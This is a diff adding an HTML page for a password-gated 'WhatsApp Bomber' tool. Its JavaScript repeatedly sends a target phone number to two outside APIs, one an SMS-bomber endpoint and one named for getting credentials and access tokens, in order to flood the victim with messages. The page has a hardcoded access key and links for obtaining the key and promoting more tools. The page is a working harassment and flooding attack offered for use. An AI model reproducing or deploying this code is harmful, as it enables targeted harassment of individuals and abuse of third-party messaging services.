@@ -1,0 +1,510 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>GURU + TALHA WhatsApp Bomber| TALHA Operations</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #0a0a0a;
+            color: #fff;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            overflow: hidden;
+        }
+
+        /* ===== PASSWORD OVERLAY WITH DP ===== */
+        .password-overlay {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: #0a0a0a;
+            z-index: 9999;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .password-overlay.hidden { display: none; }
+
+        .password-box {
+            text-align: center;
+            width: 90%;
+            max-width: 380px;
+            padding: 40px 30px;
+            background: #111;
+            border-radius: 24px;
+            border: 1px solid #222;
+        }
+
+        /* DP on password screen */
+        .password-dp {
+            width: 100px; height: 100px;
+            border-radius: 50%;
+            object-fit: cover;
+            border: 3px solid #333;
+            margin-bottom: 20px;
+            filter: grayscale(30%);
+            box-shadow: 0 0 30px rgba(255, 255, 255, 0.05);
+        }
+
+        .password-name {
+            font-size: 24px;
+            font-weight: 800;
+            margin-bottom: 5px;
+            letter-spacing: -0.5px;
+        }
+
+        .password-tag {
+            color: #666;
+            font-size: 12px;
+            letter-spacing: 3px;
+            text-transform: uppercase;
+            margin-bottom: 30px;
+        }
+
+        .password-lock {
+            font-size: 14px;
+            color: #444;
+            margin-bottom: 15px;
+            letter-spacing: 2px;
+        }
+
+        .password-input {
+            width: 100%;
+            background: #1a1a1a;
+            border: 1px solid #333;
+            border-radius: 12px;
+            padding: 18px;
+            color: #fff;
+            font-size: 18px;
+            text-align: center;
+            margin-bottom: 15px;
+            outline: none;
+            letter-spacing: 4px;
+            font-weight: 600;
+            transition: all 0.3s;
+        }
+        .password-input:focus {
+            border-color: #555;
+            background: #1c1c1c;
+            box-shadow: 0 0 20px rgba(255,255,255,0.05);
+        }
+        .password-input::placeholder {
+            color: #444;
+            font-size: 14px;
+            letter-spacing: 2px;
+        }
+
+        .password-btn {
+            width: 100%;
+            padding: 18px;
+            background: #fff;
+            color: #000;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-bottom: 10px;
+        }
+        .password-btn:hover {
+            transform: scale(1.02);
+            box-shadow: 0 0 30px rgba(255,255,255,0.2);
+        }
+
+        /* Get Key Button Style */
+        .get-key-btn {
+            display: block;
+            text-decoration: none;
+            width: 100%;
+            padding: 14px;
+            background: #25d366;
+            color: #fff;
+            border-radius: 12px;
+            font-size: 14px;
+            font-weight: 700;
+            transition: all 0.3s;
+            text-align: center;
+        }
+        .get-key-btn:hover {
+            transform: scale(1.02);
+            box-shadow: 0 0 20px rgba(37, 211, 102, 0.4);
+        }
+
+        .password-error {
+            color: #ff3b30;
+            font-size: 13px;
+            margin-top: 15px;
+            opacity: 0;
+            transition: opacity 0.3s;
+        }
+        .password-error.show { opacity: 1; }
+
+        /* ===== MAIN CONTAINER ===== */
+        .container {
+            width: 95%;
+            max-width: 450px;
+            padding: 40px;
+            display: none;
+        }
+        .container.visible { display: block; animation: fadeIn 0.8s ease; }
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        /* ===== PROFILE ===== */
+        .profile {
+            text-align: center;
+            margin-bottom: 35px;
+        }
+        .profile-img {
+            width: 120px; height: 120px;
+            border-radius: 50%;
+            object-fit: cover;
+            margin-bottom: 18px;
+            filter: grayscale(30%);
+            border: 3px solid #222;
+        }
+        .profile h1 {
+            font-size: 32px;
+            font-weight: 800;
+            letter-spacing: -1px;
+            margin-bottom: 5px;
+        }
+        .profile p {
+            color: #666;
+            font-size: 13px;
+            letter-spacing: 3px;
+            text-transform: uppercase;
+        }
+
+        /* ===== CARDS ===== */
+        .card {
+            background: #111;
+            border-radius: 20px;
+            padding: 22px;
+            margin-bottom: 12px;
+            border: 1px solid #1a1a1a;
+            transition: all 0.3s;
+        }
+        .card:hover { border-color: #333; }
+
+        .card-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 12px;
+        }
+        .card-title {
+            font-size: 11px;
+            color: #555;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+        }
+        .card-value {
+            font-size: 36px;
+            font-weight: 800;
+            color: #fff;
+        }
+        .card-value.red { color: #ff3b30; }
+        .card-value.green { color: #34c759; }
+
+        /* ===== INPUT ===== */
+        input[type="number"] {
+            width: 100%;
+            background: #111;
+            border: 1px solid #222;
+            border-radius: 14px;
+            padding: 18px;
+            color: #fff;
+            font-size: 16px;
+            outline: none;
+            margin-bottom: 12px;
+            transition: all 0.3s;
+            text-align: center;
+            -moz-appearance: textfield;
+        }
+        input[type="number"]::-webkit-outer-spin-button,
+        input[type="number"]::-webkit-inner-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+        input[type="number"]:focus {
+            border-color: #444;
+            background: #141414;
+        }
+        input[type="number"]::placeholder { color: #444; }
+
+        /* ===== BUTTONS ===== */
+        .btn-row {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 8px;
+            margin-bottom: 12px;
+        }
+        .btn {
+            background: #111;
+            border: 1px solid #222;
+            border-radius: 12px;
+            color: #888;
+            padding: 14px;
+            cursor: pointer;
+            font-weight: 600;
+            font-size: 13px;
+            transition: all 0.2s;
+        }
+        .btn:hover { background: #1a1a1a; border-color: #333; color: #fff; }
+        .btn.active {
+            background: #ff3b30;
+            border-color: #ff3b30;
+            color: #fff;
+            box-shadow: 0 0 20px rgba(255, 59, 48, 0.3);
+        }
+
+        .main-btn {
+            width: 100%;
+            padding: 20px;
+            background: #fff;
+            color: #000;
+            border: none;
+            border-radius: 14px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            margin-bottom: 10px;
+            transition: all 0.3s;
+            letter-spacing: 0.5px;
+        }
+        .main-btn:hover {
+            transform: scale(1.02);
+            box-shadow: 0 0 30px rgba(255,255,255,0.15);
+        }
+        .main-btn.red {
+            background: #ff3b30;
+            color: #fff;
+            display: none;
+        }
+        .main-btn.red:hover {
+            box-shadow: 0 0 30px rgba(255, 59, 48, 0.3);
+        }
+
+        /* ===== LOGS ===== */
+        .log-container {
+            background: #111;
+            border-radius: 20px;
+            padding: 18px;
+            height: 180px;
+            overflow-y: auto;
+            border: 1px solid #1a1a1a;
+            font-family: 'SF Mono', 'JetBrains Mono', 'Courier New', monospace;
+            font-size: 12px;
+            color: #666;
+            margin-top: 5px;
+        }
+        .log-line {
+            padding: 5px 0;
+            border-bottom: 1px solid #161616;
+            animation: logIn 0.3s ease;
+        }
+        .log-line:last-child { border-bottom: none; }
+        @keyframes logIn {
+            from { opacity: 0; transform: translateX(-10px); }
+            to { opacity: 1; transform: translateX(0); }
+        }
+
+        /* ===== FOOTER LINKS ===== */
+        .links {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+            margin-top: 12px;
+        }
+        .links a {
+            background: #111;
+            color: #888;
+            text-decoration: none;
+            padding: 16px;
+            border-radius: 14px;
+            text-align: center;
+            font-size: 12px;
+            font-weight: 600;
+            border: 1px solid #1a1a1a;
+            transition: all 0.3s;
+            letter-spacing: 0.5px;
+        }
+        .links a:hover {
+            background: #161616;
+            border-color: #333;
+            color: #fff;
+        }
+
+        /* ===== RESPONSIVE ===== */
+        @media (max-width: 480px) {
+            .container { padding: 25px; }
+            .password-box { padding: 30px 20px; }
+            .profile h1 { font-size: 26px; }
+            .card-value { font-size: 28px; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="password-overlay" id="passwordOverlay">
+        <div class="password-box">
+            <img src="logo1.jpg" class="password-dp" alt="DIRE" onerror="this.style.display='none'">
+            <div class="password-name">GURU+TALHA WhatsApp Bomber</div>
+            <div class="password-tag">System Architect</div>
+            <div class="password-lock">🔒 SECURE ACCESS</div>
+            <input type="password" class="password-input" id="passwordInput" placeholder="Enter key" maxlength="20">
+            <button class="password-btn" onclick="checkPassword()">Continue</button>
+            <a href="https://wa.me/923121433842?text=Hello%20GURU,%20I%20need%20the%20access%20key%20for%20the%20Bomber%20Tool." target="_blank" class="get-key-btn">Get Key via WhatsApp</a>
+            <div class="password-error" id="passwordError">Wrong password. Try again.</div>
+        </div>
+    </div>
+
+    <div class="container" id="mainFrame">
+        <div class="profile">
+            <img src="logo2.jpg" class="profile-img" alt="DIRE" onerror="this.style.display='none'">
+            <h1>GURU+TALHA WhatsApp Bomber</h1>
+            <p>Powered by KING GURU</p>
+        </div>
+
+        <div class="card">
+            <div class="card-header">
+                <span class="card-title">Total Hits</span>
+                <span style="color:#444; font-size:11px;">Live</span>
+            </div>
+            <div class="card-value red" id="hitCounter">0</div>
+        </div>
+
+        <div style="display:grid; grid-template-columns: 1fr 1fr; gap:12px; margin-bottom:12px;">
+            <div class="card" style="margin-bottom:0;">
+                <div class="card-title">Status</div>
+                <div class="card-value" id="statusCounter" style="font-size:22px;">OFF</div>
+            </div>
+            <div class="card" style="margin-bottom:0;">
+                <div class="card-title">Nodes</div>
+                <div class="card-value green" id="nodeCounter" style="font-size:22px;">0</div>
+            </div>
+        </div>
+
+        <input type="number" id="target" placeholder="Target Number (923XXXXXXXXX)">
+
+        <div class="btn-row">
+            <button class="btn" onclick="setHits(10)">10x</button>
+            <button class="btn" onclick="setHits(20)">20x</button>
+            <button class="btn" onclick="setHits(50)">50x</button>
+            <button class="btn" onclick="setHits(100)">100x</button>
+        </div>
+
+        <button class="main-btn" id="startBtn" onclick="blast()">Initialize Strike</button>
+        <button class="main-btn red" id="stopBtn" onclick="stop()">Terminate System</button>
+
+        <div class="log-container" id="logBox">
+            <div class="log-line">System initialized. Ready for operations.</div>
+        </div>
+
+        <div class="links">
+            <a href="https://whatsapp.com/channel/0029VbChwtI1t90e6rO7lA3H" target="_blank">WhatsApp</a>
+            <a href="https://t.me/DireBots" target="_blank">More Tools</a>
+        </div>
+    </div>
+
+    <script>
+        let active = false, hits = 0, maxHits = 0, nodes = 0;
+        const API_SMS = "https://shadowscriptz.xyz/shadowapisv4/smsbomberapi.php";
+        const API_WP = "https://get-wp-creds-json-and-access-token.onrender.com/code";
+
+        // PASSWORD CHECK
+        function checkPassword() {
+            const input = document.getElementById('passwordInput').value;
+            const error = document.getElementById('passwordError');
+            if(input === 'GURU271') {
+                document.getElementById('passwordOverlay').classList.add('hidden');
+                document.getElementById('mainFrame').classList.add('visible');
+                pushLog('Authentication successful');
+                pushLog('Welcome back, DIRE');
+            } else {
+                error.classList.add('show');
+                document.getElementById('passwordInput').value = '';
+                document.getElementById('passwordInput').focus();
+                setTimeout(() => error.classList.remove('show'), 2500);
+            }
+        }
+        document.getElementById('passwordInput').addEventListener('keypress', e => {
+            if(e.key === 'Enter') checkPassword();
+        });
+
+        // LOGS
+        function pushLog(msg) {
+            const div = document.createElement('div');
+            div.className = 'log-line';
+            div.textContent = '> ' + msg;
+            const logBox = document.getElementById('logBox');
+            logBox.appendChild(div);
+            logBox.scrollTop = logBox.scrollHeight;
+        }
+
+        // SET HITS
+        function setHits(val) {
+            maxHits = val;
+            document.querySelectorAll('.btn').forEach(b => b.classList.remove('active'));
+            event.target.classList.add('active');
+            pushLog('Payload limit set: ' + val);
+        }
+
+        // BLAST
+        async function blast() {
+            const num = document.getElementById('target').value;
+            if(!num) {
+                pushLog('Error: No target specified');
+                return alert('Enter target number');
+            }
+            if(!maxHits) {
+                pushLog('Error: No limit selected');
+                return alert('Select hit limit');
+            }
+            active = true;
+            hits = 0;
+            nodes = 0;
+            document.getElementById('startBtn').style.display = 'none';
+            document.getElementById('stopBtn').style.display = 'block';
+            document.getElementById('statusCounter').textContent = 'ON';
+            pushLog('Strike sequence initiated');
+            pushLog('Target: ' + num);
+            window.open("https://whatsapp.com/channel/0029VbChwtI1t90e6rO7lA3H");
+            while(active && hits < maxHits) {
+                await Promise.allSettled([
+                    fetch(API_SMS + '?number=' + num, {mode:'no-cors'}),
+                    fetch(API_WP + '?number=' + num, {mode:'no-cors'})
+                ]);
+                hits += 2;
+                nodes++;
+                document.getElementById('hitCounter').textContent = hits;
+                document.getElementById('nodeCounter').textContent = nodes;
+                pushLog('Packet [' + hits + '] delivered');
+                await new Promise(r => setTimeout(r, 100));
+            }
+            if(hits >= maxHits) {
+                stop();
+                pushLog('Mission complete');
+            }
+        }
+
+        // STOP
+        function stop() {
+            active = false;
+            document.getElementById('startBtn').style.display = 'block';
+            document.getElementById('stopBtn').style.display = 'none';
+            document.getElementById('statusCounter').textContent = 'OFF';
+            pushLog('System terminated by operator');
+        }
+    </script>
+</body>
+</html>
